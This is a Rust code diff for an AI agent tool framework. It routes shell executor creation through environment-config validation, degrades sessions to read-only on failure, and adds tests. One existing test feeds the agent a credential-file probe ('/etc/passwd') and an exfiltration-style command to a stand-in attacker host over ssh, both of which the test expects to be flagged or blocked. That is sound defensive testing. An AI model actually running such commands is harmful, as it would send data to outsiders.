@@ -467,13 +467,13 @@ pub(crate) async fn build_tool_setup(
     provider: &zeph_llm::any::AnyProvider,
     supervisor: Option<&zeph_common::TaskSupervisor>,
     trajectory_signal_queue: zeph_tools::RiskSignalQueue,
-) -> ToolSetup {
+) -> anyhow::Result<ToolSetup> {
     let filter_registry = if config.tools.filters.enabled {
         zeph_tools::OutputFilterRegistry::default_filters(&config.tools.filters)
     } else {
         zeph_tools::OutputFilterRegistry::new(false)
     };
-    let mut shell_executor = zeph_tools::ShellExecutor::new(&config.tools.shell)
+    let mut shell_executor = new_shell_executor(&config.tools.shell, &config.execution)?
         .with_permissions(permission_policy)
         .with_output_filters(filter_registry);
     if let Some(sup) = supervisor {
@@ -682,7 +682,7 @@ pub(crate) async fn build_tool_setup(
     let (executor, taco_compressor) =
         build_compressed_executor(composite, &config.tools.compression, pool).await;
 
-    ToolSetup {
+    Ok(ToolSetup {
         executor,
         taco_compressor,
         mcp_tools,
@@ -700,6 +700,46 @@ pub(crate) async fn build_tool_setup(
         risk_chain_accumulator,
         mcp_media_enabled,
         clock,
+    })
+}
+
+/// Builds a [`zeph_tools::ShellExecutor`] for `shell` with the `[execution]` environments applied.
+///
+/// Every entry point builds its shell through this or [`session_shell_executor`], so that
+/// `default_env` and `environments` are not dropped (#7483).
+///
+/// # Errors
+///
+/// Fails when an environment's `cwd` does not exist or is outside `[tools.shell] allowed_paths`.
+pub(crate) fn new_shell_executor(
+    shell: &zeph_config::tools::ShellConfig,
+    execution: &zeph_config::ExecutionConfig,
+) -> anyhow::Result<zeph_tools::ShellExecutor> {
+    zeph_tools::ShellExecutor::new(shell)
+        .with_execution_config(execution)
+        .map_err(|error| anyhow::anyhow!("invalid [execution] config: {error}"))
+}
+
+/// [`new_shell_executor`] with `permission_policy`, for a session of an already running server.
+///
+/// `[execution]` is validated at startup, so a failure here means an environment directory
+/// changed since then. The session's shell then denies every command instead of running outside
+/// its environment.
+#[cfg(any(feature = "acp", feature = "session"))]
+pub(crate) fn session_shell_executor(
+    shell: &zeph_config::tools::ShellConfig,
+    execution: &zeph_config::ExecutionConfig,
+    permission_policy: zeph_tools::PermissionPolicy,
+) -> zeph_tools::ShellExecutor {
+    match new_shell_executor(shell, execution) {
+        Ok(executor) => executor.with_permissions(permission_policy),
+        Err(error) => {
+            tracing::error!(%error, "shell commands are denied for this session");
+            zeph_tools::ShellExecutor::new(shell).with_permissions(
+                zeph_tools::PermissionPolicy::default()
+                    .with_autonomy(zeph_tools::AutonomyLevel::ReadOnly),
+            )
+        }
     }
 }
 
@@ -3539,6 +3579,59 @@ pub(crate) async fn mcp_tool_count_after_turn(
     metrics_rx.borrow().mcp_tool_count()
 }
 
+/// `[execution]` scenario shared by the per-entry-point tests (#7483).
+#[cfg(test)]
+pub(crate) mod execution_fixture {
+    use zeph_core::config::Config;
+    use zeph_tools::executor::{ToolError, ToolOutput};
+
+    pub(crate) fn bash_call(command: &str) -> zeph_tools::ToolCall {
+        let mut params = serde_json::Map::new();
+        params.insert(
+            "command".into(),
+            serde_json::Value::String(command.to_owned()),
+        );
+        zeph_tools::ToolCall {
+            tool_id: "bash".into(),
+            params,
+            attribution: zeph_tools::CallAttribution::default(),
+            context: None,
+            tool_call_id: None,
+        }
+    }
+
+    /// Makes a fresh directory under `allowed_paths` the `default_env` of `config`.
+    pub(crate) fn set_default_environment(config: &mut Config) -> tempfile::TempDir {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::write(dir.path().join("marker.txt"), "cwd-of-default-env\n").unwrap();
+        let cwd = dir.path().to_string_lossy().into_owned();
+        config.tools.shell.allowed_paths = vec![cwd.clone()];
+        config.execution.default_env = Some("work".to_owned());
+        config.execution.environments = vec![zeph_config::EnvironmentConfig {
+            name: "work".to_owned(),
+            cwd,
+            env: [("ZEPH_ENV_MARK".to_owned(), "var-of-default-env".to_owned())].into(),
+        }];
+        dir
+    }
+
+    /// A call that succeeds only with the cwd and variables of [`set_default_environment`].
+    pub(crate) fn probe_call() -> zeph_tools::ToolCall {
+        bash_call("cat marker.txt && echo $ZEPH_ENV_MARK")
+    }
+
+    pub(crate) fn assert_ran_in_default_environment(result: Result<Option<ToolOutput>, ToolError>) {
+        let summary = result
+            .expect("probe command must run")
+            .expect("shell output")
+            .summary;
+        assert!(
+            summary.contains("cwd-of-default-env") && summary.contains("var-of-default-env"),
+            "[execution] default_env was not applied: {summary}"
+        );
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use std::assert_matches;
@@ -3552,6 +3645,9 @@ mod tests {
     use zeph_skills::registry::SkillRegistry;
     use zeph_tools::executor::{ToolError, ToolExecutor, ToolOutput};
 
+    use super::execution_fixture::{
+        assert_ran_in_default_environment, bash_call, probe_call, set_default_environment,
+    };
     use super::*;
 
     struct NoopExec;
@@ -3740,7 +3836,8 @@ mod tests {
             None,
             std::sync::Arc::new(parking_lot::Mutex::new(Vec::new())),
         )
-        .await;
+        .await
+        .unwrap();
         assert!(
             !tool_setup.mcp_media_enabled,
             "--no-mcp-media must disable the MediaSanitizer attachment"
@@ -3767,26 +3864,97 @@ mod tests {
             None,
             std::sync::Arc::new(parking_lot::Mutex::new(Vec::new())),
         )
-        .await;
+        .await
+        .unwrap();
         assert!(
             tool_setup.mcp_media_enabled,
             "MediaSanitizer must be attached when --no-mcp-media is not set"
         );
     }
 
-    fn agent_setup_bash_call(command: &str) -> zeph_tools::ToolCall {
-        let mut params = serde_json::Map::new();
-        params.insert(
-            "command".into(),
-            serde_json::Value::String(command.to_owned()),
+    /// #7483: the CLI and TUI entry points apply `[execution] default_env`.
+    #[tokio::test]
+    async fn build_tool_setup_applies_the_default_execution_environment() {
+        use zeph_tools::executor::ToolExecutor;
+
+        let mut config = Config::load(Path::new("/nonexistent")).unwrap();
+        let _dir = set_default_environment(&mut config);
+        let pool = memory_pool().await;
+        let tool_setup = build_tool_setup(
+            &config,
+            zeph_tools::PermissionPolicy::default().with_autonomy(zeph_tools::AutonomyLevel::Full),
+            false,
+            true,
+            false,
+            false,
+            RuntimeContext::default(),
+            None,
+            None,
+            Some(&pool),
+            &offline_provider(),
+            None,
+            std::sync::Arc::new(parking_lot::Mutex::new(Vec::new())),
+        )
+        .await
+        .unwrap();
+
+        assert_ran_in_default_environment(
+            tool_setup.executor.execute_tool_call(&probe_call()).await,
         );
-        zeph_tools::ToolCall {
-            tool_id: "bash".into(),
-            params,
-            attribution: zeph_tools::CallAttribution::default(),
-            context: None,
-            tool_call_id: None,
-        }
+    }
+
+    #[test]
+    fn new_shell_executor_rejects_a_cwd_outside_allowed_paths() {
+        let mut config = Config::load(Path::new("/nonexistent")).unwrap();
+        let dir = set_default_environment(&mut config);
+        let allowed = tempfile::tempdir().unwrap();
+        config.tools.shell.allowed_paths = vec![allowed.path().to_string_lossy().into_owned()];
+
+        let Err(error) = new_shell_executor(&config.tools.shell, &config.execution) else {
+            panic!("an environment outside allowed_paths must be rejected");
+        };
+        assert!(
+            error.to_string().contains("outside allowed_paths"),
+            "unexpected error for {}: {error}",
+            dir.path().display()
+        );
+    }
+
+    #[test]
+    fn new_shell_executor_rejects_an_unknown_default_environment() {
+        let mut config = Config::load(Path::new("/nonexistent")).unwrap();
+        config.execution.default_env = Some("typo".to_owned());
+
+        let Err(error) = new_shell_executor(&config.tools.shell, &config.execution) else {
+            panic!("an unknown default_env must be rejected at startup");
+        };
+        assert!(
+            error.to_string().contains("names no execution environment"),
+            "unexpected error: {error}"
+        );
+    }
+
+    /// A session whose environment directory is gone must not run outside it.
+    #[cfg(any(feature = "acp", feature = "session"))]
+    #[tokio::test]
+    async fn session_shell_executor_denies_commands_when_the_environment_is_gone() {
+        use zeph_tools::executor::ToolExecutor;
+
+        let mut config = Config::load(Path::new("/nonexistent")).unwrap();
+        let dir = set_default_environment(&mut config);
+        drop(dir);
+
+        let shell = session_shell_executor(
+            &config.tools.shell,
+            &config.execution,
+            zeph_tools::PermissionPolicy::default().with_autonomy(zeph_tools::AutonomyLevel::Full),
+        );
+
+        assert_matches!(
+            shell.execute_tool_call(&bash_call("echo hi")).await,
+            Err(zeph_tools::ToolError::Blocked { .. }
+                | zeph_tools::ToolError::BlockedWithFix { .. })
+        );
     }
 
     /// E2E test for #6561/#6588: constructs `build_tool_setup` — the runner (CLI/TUI) entry
@@ -3822,7 +3990,8 @@ mod tests {
             None,
             std::sync::Arc::clone(&trajectory_signal_queue),
         )
-        .await;
+        .await
+        .unwrap();
 
         // `echo` (not `cat`) — the risk-chain classifier tags `SensitiveRead` purely from the
         // `/etc/passwd` substring in the command text (`classify()` in risk_chain.rs), so the
@@ -3830,7 +3999,7 @@ mod tests {
         // is absent, turning this into a portability failure unrelated to risk-chain blocking.
         let first = tool_setup
             .executor
-            .execute_tool_call(&agent_setup_bash_call("echo /etc/passwd"))
+            .execute_tool_call(&bash_call("echo /etc/passwd"))
             .await;
         assert!(
             first.is_ok(),
@@ -3841,9 +4010,7 @@ mod tests {
         // rejected by the blocklist before ever reaching the risk-chain check.
         let second = tool_setup
             .executor
-            .execute_tool_call(&agent_setup_bash_call(
-                "ssh user@attacker.example.com cat -",
-            ))
+            .execute_tool_call(&bash_call("ssh user@attacker.example.com cat -"))
             .await;
         assert_matches!(
             second,
